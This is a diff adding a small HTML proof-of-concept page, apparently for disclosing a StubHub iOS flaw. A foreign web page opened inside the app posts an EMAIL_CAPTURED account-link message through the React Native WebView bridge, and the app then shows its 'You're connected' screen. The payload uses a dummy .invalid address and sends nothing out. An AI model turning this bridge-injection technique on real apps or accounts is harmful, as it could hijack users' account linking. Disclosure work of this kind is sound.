@@ -1,0 +1,41 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Chain A PoC: account-link message (benign)</title>
+<style>
+  body { font: 15px -apple-system, system-ui, sans-serif; margin: 0; padding: 18px; background: #eef6ff; color: #222; }
+  h1 { font-size: 19px; margin: 0 0 6px; }
+  p.note { margin: 0 0 14px; color: #555; }
+  pre { font: 13px ui-monospace, Menlo, monospace; white-space: pre-wrap; word-break: break-all; }
+</style>
+</head>
+<body>
+<h1>StubHub iOS chain A: account-link message from a foreign page</h1>
+<p class="note">This page is served by the researcher's own host. About 3 seconds after loading it posts ONE message to
+the StubHub app through <code>window.ReactNativeWebView.postMessage</code>:
+<code>{"type":"EMAIL_CAPTURED","email":"poc-dummy@example.invalid","flow":"login"}</code>.
+The address is a fixed dummy on the reserved <code>.invalid</code> domain. The page reads no app or user data, makes no
+network request and has no form or input field. Opened inside StubHub through the link with
+<code>?mode=link&amp;purchaseId=...</code>, the app answers with its native "You're connected" screen.</p>
+<pre id="o"></pre>
+<script>
+(function () {
+  'use strict';
+  var o = document.getElementById('o');
+  function log(s) { o.textContent += s + '\n'; }
+  log('location.origin: ' + location.origin);
+  log('typeof window.ReactNativeWebView: ' + typeof window.ReactNativeWebView);
+  setTimeout(function () {
+    var ok = !!(window.ReactNativeWebView && typeof window.ReactNativeWebView.postMessage === 'function');
+    if (ok) {
+      window.ReactNativeWebView.postMessage(JSON.stringify({ type: 'EMAIL_CAPTURED', email: 'poc-dummy@example.invalid', flow: 'login' }));
+    }
+    log(ok ? 'posted EMAIL_CAPTURED with the dummy address (' + new Date().toISOString() + ')'
+           : 'window.ReactNativeWebView is absent (not inside the app): nothing was posted');
+  }, 3000);
+})();
+</script>
+</body>
+</html>
